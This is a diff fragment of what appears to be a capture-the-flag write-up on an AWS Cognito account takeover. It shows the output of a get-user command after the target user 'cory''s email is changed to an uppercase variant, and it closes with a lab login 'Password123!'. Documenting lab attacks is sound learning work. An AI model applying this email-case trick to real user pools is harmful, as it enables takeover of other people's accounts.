@@ -110,3 +110,23 @@ In this case its only `name` and `value`
 
 Then following the articles steps ill update the email to the target `cory` with a uppercase character
 
+```python
+❯❯❯ aws cognito-idp get-user --region us-east-1 --access-token $TOKEN
+{
+    "Username": "a4f814d8-d0a1-70da-e758-c74857f994cd",
+    "UserAttributes": [
+        {
+            "Name": "email",
+            "Value": "Cory@hacksmarter.hsm"
+        },
+        {
+            "Name": "sub",
+            "Value": "a4f814d8-d0a1-70da-e758-c74857f994cd"
+        }
+    ]
+}
+```
+
+Then running the same command to verify the change i can see the change in the email
+
+Now i should be able to login as `Cory.hacksmarter.hsm:Password123!`
